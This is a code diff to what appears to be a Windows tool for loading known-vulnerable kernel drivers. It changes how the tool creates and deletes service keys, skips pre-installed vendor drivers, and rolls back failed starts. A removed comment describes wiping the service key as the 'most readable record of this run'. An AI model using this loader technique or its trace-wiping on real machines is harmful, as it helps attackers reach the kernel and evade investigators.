@@ -205,6 +205,7 @@ BOOL KDUProvLoadVulnerableDriver(
 )
 {
     BOOL     bLoaded = FALSE;
+    BOOL     bCreatedNew = FALSE;
     NTSTATUS ntStatus;
 
     LPWSTR   lpFullFileName = Context->DriverFileName;
@@ -222,31 +223,34 @@ BOOL KDUProvLoadVulnerableDriver(
     if (Context->ServiceName[0] == 0)
         supRandomHexName(L"s", Context->ServiceName, RTL_NUMBER_OF(Context->ServiceName));
 
-    //
-    // Load driver. Prefer the random service key; some third-party drivers
-    // resolve their own service entry by name, so retry with the original
-    // provider name if the randomized load fails.
-    //
-    ntStatus = supLoadDriver(
-        (Context->ServiceName[0] != 0) ? Context->ServiceName : lpDriverName,
-        lpFullFileName,
-        FALSE);
-
-    if (!NT_SUCCESS(ntStatus) &&
-        Context->ServiceName[0] != 0 &&
-        _strcmpi(Context->ServiceName, lpDriverName) != 0)
-    {
-        StringCchCopyW(Context->ServiceName,
-            RTL_NUMBER_OF(Context->ServiceName),
-            lpDriverName);
-
-        ntStatus = supLoadDriver(lpDriverName, lpFullFileName, FALSE);
+    if (Context->ServiceName[0] == 0) {
+        supPrintfEvent(kduEventError,
+            "[!] Unable to generate a service key name, abort\r\n");
+        supSecurelyDeleteFile(lpFullFileName);
+        return FALSE;
     }
 
+    //
+    // Load with the randomized service key only. Falling back to the vendor
+    // name would overwrite (and later delete) a service key that may belong
+    // to an installed vendor driver.
+    //
+    ntStatus = supLoadDriverEx(Context->ServiceName,
+        lpFullFileName,
+        FALSE,
+        NULL,
+        NULL,
+        &bCreatedNew);
+
     if (NT_SUCCESS(ntStatus)) {
+
         supPrintfEvent(kduEventInformation,
             "[+] Vulnerable driver \"%ws\" loaded\r\n", lpDriverName);
+
+        Context->bLoadedByUs = TRUE;
+        Context->bServiceKeyCreated = bCreatedNew;
         bLoaded = TRUE;
+
     }
     else {
 
@@ -297,6 +301,9 @@ BOOL KDUProvStartVulnerableDriver(
 {
     BOOL bLoaded = FALSE;
 
+    Context->bLoadedByUs = FALSE;
+    Context->bServiceKeyCreated = FALSE;
+
     //
     // Check if driver already loaded.
     //
@@ -305,6 +312,10 @@ BOOL KDUProvStartVulnerableDriver(
         supPrintfEvent(kduEventError,
             "[!] Vulnerable driver is already loaded\r\n");
 
+        //
+        // The driver belongs to vendor software: open it, but never unload it
+        // or delete its service key on release.
+        //
         bLoaded = TRUE;
     }
     else {
@@ -398,46 +409,49 @@ void KDUProvStopVulnerableDriver(
     LPCWSTR lpDriverName;
     LPWSTR lpFullFileName = Context->DriverFileName;
 
+    //
+    // Never touch a driver that was already loaded before this process ran.
+    //
+    if (!Context->bLoadedByUs) {
+
+        supPrintfEvent(kduEventInformation,
+            "[~] Vulnerable driver was not loaded by this process, leaving it intact\r\n");
+
+        return;
+    }
+
     lpDriverName = (Context->ServiceName[0] != 0) ?
         Context->ServiceName :
         Context->Provider->LoadData->DriverName;
 
-    ntStatus = supUnloadDriver(lpDriverName, TRUE);
+    //
+    // Delete the service key only when this process created it.
+    //
+    ntStatus = supUnloadDriver(lpDriverName,
+        Context->bServiceKeyCreated ? TRUE : FALSE);
+
     if (!NT_SUCCESS(ntStatus)) {
 
         supShowHardError("[!] Unable to unload vulnerable driver", ntStatus);
 
         //
-        // Even when the unload fails the service key must not survive: it is
-        // the most readable record of this run.
+        // Keep the service key and the staged file: they are the only way to
+        // retry the unload. Deleting the key here would leave an unloadable
+        // driver resident until the next reboot.
         //
-        {
-            WCHAR szKey[MAX_PATH + 64];
-
-            if (SUCCEEDED(StringCchPrintfW(szKey,
-                RTL_NUMBER_OF(szKey),
-                L"System\\CurrentControlSet\\Services\\%ws",
-                lpDriverName)))
-            {
-                supRegDeleteKeyTree(HKEY_LOCAL_MACHINE, szKey);
-            }
-        }
-
+        supPrintfEvent(kduEventWarning,
+            "[~] Service key and file kept for a retry (unload the driver and remove them manually)\r\n");
+        return;
     }
-    else {
 
-        supPrintfEvent(kduEventInformation,
-            "[+] Vulnerable driver \"%ws\" unloaded\r\n",
-            lpDriverName);
+    supPrintfEvent(kduEventInformation,
+        "[+] Vulnerable driver \"%ws\" unloaded\r\n",
+        lpDriverName);
 
-        Context->ProviderState = StateUnloaded;
-
-    }
+    Context->ProviderState = StateUnloaded;
 
     //
-    // Overwrite and remove the staged image in both outcomes. When the unload
-    // failed the file is still mapped and the delete will not succeed, but the
-    // attempt costs nothing.
+    // Overwrite and remove the staged image once the driver is gone.
     //
     if (supSecurelyDeleteFile(lpFullFileName))
         printf_s("[+] Vulnerable driver file removed\r\n");
@@ -1112,6 +1126,22 @@ PKDU_CONTEXT WINAPI KDUProviderCreate(
             }
         }
 
+        //
+        // Reject incomplete entries: this is what an empty embedded database
+        // looks like and it must not be mistaken for a working provider.
+        //
+        if (provLoadData->DriverName == NULL ||
+            provLoadData->DriverName[0] == 0 ||
+            provLoadData->DeviceName == NULL ||
+            provLoadData->DeviceName[0] == 0 ||
+            provLoadData->SupportedShellFlags == 0)
+        {
+            supPrintfEvent(kduEventError,
+                "[!] Provider entry %lu is incomplete (no usable database), abort\r\n",
+                provLoadData->ProviderId);
+            break;
+        }
+
         prov = &g_KDUProviders[providerId];
         prov->LoadData = provLoadData;
 
@@ -1292,6 +1322,26 @@ PKDU_CONTEXT WINAPI KDUProviderCreate(
 
             }
             else {
+
+                //
+                // Roll back everything this attempt created: device handle,
+                // loaded driver, service key and the staged driver file.
+                //
+                supPrintfEvent(kduEventError,
+                    "[!] Provider start failed, rolling back\r\n");
+
+                if (Context->DeviceHandle) {
+                    NtClose(Context->DeviceHandle);
+                    Context->DeviceHandle = NULL;
+                }
+
+                if (Context->bLoadedByUs) {
+                    Context->Provider->Callbacks.StopVulnerableDriver(Context);
+                }
+                else if (Context->DriverFileName) {
+                    supSecurelyDeleteFile(Context->DriverFileName);
+                }
+
                 supHeapFree(Context->DriverFileName);
                 supHeapFree(Context);
                 Context = NULL;
@@ -1320,6 +1370,15 @@ VOID WINAPI KDUProviderRelease(
     FUNCTION_ENTER_MSG(__FUNCTION__);
 
     if (Context) {
+
+        //
+        // Release the victim first. It is an independent driver and has to be
+        // unloaded even when the provider path failed in the middle.
+        //
+        if (Context->bVictimLoaded && Context->Victim) {
+            VpRelease(Context->Victim, NULL);
+            Context->bVictimLoaded = FALSE;
+        }
 
         if (Context->ProviderState == StateLoaded) {
 
